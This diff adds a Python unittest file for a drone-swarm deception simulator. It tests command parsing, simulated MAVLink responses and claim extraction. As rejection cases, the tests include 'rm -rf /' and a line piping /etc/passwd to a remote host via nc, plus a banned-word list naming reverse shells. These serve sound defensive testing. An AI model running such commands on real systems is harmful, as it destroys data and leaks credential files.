@@ -1,0 +1,117 @@
+import random
+import unittest
+
+from hdsim.console import Command, parse_command, render_response, extract_claims, wire_facts, surface_menu, SURFACES
+from hdsim.observe import Defense, _Emitter
+from hdsim.invariants import InvariantState
+from hdsim.world import build_world
+from hdsim.skills.catalog import load_attack_skills
+
+SK = load_attack_skills()
+
+
+class ParseTest(unittest.TestCase):
+    def test_each_surface_has_a_verb_and_parses(self):
+        for line, surface, verb in [
+            ("wifi scan", "radio", "scan"),
+            ("wifi join swarm-net key123", "radio", "join"),
+            ("mav PARAM_REQUEST_LIST", "mavlink", "param_request_list"),
+            ("mav COMMAND_LONG command=MAV_CMD_COMPONENT_ARM_DISARM param1=1", "mavlink", "command_long"),
+            ("sh cat /etc/os-release", "shell", "cat"),
+            ("http GET /status", "http", "get"),
+        ]:
+            c = parse_command(line)
+            self.assertIsInstance(c, Command)
+            self.assertEqual(c.surface, surface)
+            self.assertEqual(c.verb, verb)
+
+    def test_unknown_command_is_rejected_with_a_reason(self):
+        c = parse_command("rm -rf /")
+        self.assertFalse(c.ok)
+        self.assertIn("unknown", c.error.lower())
+
+    def test_mav_fields_become_a_mapping(self):
+        c = parse_command("mav COMMAND_LONG command=MAV_CMD_DO_SET_MODE param1=4")
+        self.assertEqual(c.verb, "command_long")
+        self.assertEqual(c.fields["command"], "MAV_CMD_DO_SET_MODE")
+        self.assertEqual(c.fields["param1"], "4")
+
+    def test_a_command_carries_no_payload_grammar(self):
+        # the grammar is a closed set of protocol verbs; there is no place to pass a shell pipeline
+        c = parse_command("sh cat /etc/passwd | nc 10.0.0.1 4444")
+        self.assertFalse(c.ok)
+
+
+class RenderGenuineTest(unittest.TestCase):
+    def setUp(self):
+        self.w = build_world(6, 0.4, 3, SK)
+        self.real = next(n for n in self.w.nodes if n.theta == "real" and n.role != "relay")
+        self.gcs = next(n for n in self.w.nodes if n.theta == "gcs")
+
+    def _em(self, node):
+        return _Emitter(node, self.w, None, InvariantState(), random.Random(1), 120.0)
+
+    def test_param_list_shows_firmware_and_is_deterministic(self):
+        a = render_response(parse_command("mav PARAM_REQUEST_LIST"), self.real, self._em(self.real), self.w, random.Random(5))
+        b = render_response(parse_command("mav PARAM_REQUEST_LIST"), self.real, self._em(self.real), self.w, random.Random(5))
+        self.assertEqual(a, b)
+        self.assertIn("PARAM_VALUE", a)
+
+    def test_position_matches_the_emitter_track(self):
+        txt = render_response(parse_command("mav REQUEST_DATA_STREAM"), self.real, self._em(self.real), self.w, random.Random(5))
+        self.assertIn("GLOBAL_POSITION_INT", txt)
+
+    def test_arm_on_a_real_drone_reports_a_result(self):
+        txt = render_response(parse_command("mav COMMAND_LONG command=MAV_CMD_COMPONENT_ARM_DISARM param1=1"),
+                              self.real, self._em(self.real), self.w, random.Random(5))
+        self.assertIn("COMMAND_ACK", txt)
+
+    def test_response_text_carries_no_ground_truth(self):
+        for line in ("mav PARAM_REQUEST_LIST", "mav REQUEST_DATA_STREAM", "http GET /status", "sh cat /etc/os-release"):
+            txt = render_response(parse_command(line), self.real, self._em(self.real), self.w, random.Random(5))
+            for banned in ("theta", "honey", "real", "decoy", "fake"):
+                self.assertNotIn(banned, txt.lower())
+
+
+class ClaimsTest(unittest.TestCase):
+    def test_arm_ack_supports_c2_control(self):
+        txt = "COMMAND_ACK {command: MAV_CMD_COMPONENT_ARM_DISARM, result: MAV_RESULT_ACCEPTED}"
+        kinds = extract_claims(parse_command("mav COMMAND_LONG command=MAV_CMD_COMPONENT_ARM_DISARM param1=1"), txt)
+        self.assertIn("c2_control", kinds)
+
+    def test_rejected_ack_supports_nothing(self):
+        txt = "COMMAND_ACK {command: MAV_CMD_COMPONENT_ARM_DISARM, result: MAV_RESULT_DENIED}"
+        kinds = extract_claims(parse_command("mav COMMAND_LONG command=MAV_CMD_COMPONENT_ARM_DISARM param1=1"), txt)
+        self.assertNotIn("c2_control", kinds)
+
+    def test_param_list_supports_params(self):
+        kinds = extract_claims(parse_command("mav PARAM_REQUEST_LIST"), "PARAM_VALUE {id: SYSID_THISMAV, value: 2}")
+        self.assertIn("params", kinds)
+
+
+class SurfaceTableTest(unittest.TestCase):
+    def test_every_surface_lists_its_verbs(self):
+        self.assertEqual(set(SURFACES), {"radio", "mavlink", "shell", "http"})
+        for s, spec in SURFACES.items():
+            self.assertTrue(spec["verbs"])
+
+
+class WireFactsTest(unittest.TestCase):
+    def test_only_claims_within_the_cards_yields_are_kept(self):
+        c = parse_command("mav PARAM_REQUEST_LIST")
+        text = "PARAM_VALUE {id: SYSID_THISMAV, value: 2}"
+        self.assertEqual([k for k, _, _ in wire_facts(c, text, {"params"})], ["params"])
+        self.assertEqual(wire_facts(c, text, {"mission"}), [])
+
+    def test_fact_value_is_the_response_line(self):
+        c = parse_command("mav MISSION_REQUEST_LIST")
+        fx = wire_facts(c, "MISSION_COUNT {count: 4, mission: M-12, current: 1}", {"mission"})
+        self.assertEqual(len(fx), 1)
+        self.assertIn("MISSION_COUNT", fx[0][2])
+
+    def test_menu_lists_four_surfaces_and_no_payloads(self):
+        m = surface_menu()
+        for s in ("radio", "mavlink", "shell", "http"):
+            self.assertIn(s, m)
+        for banned in ("exploit", "payload", "reverse shell", "nc "):
+            self.assertNotIn(banned, m.lower())
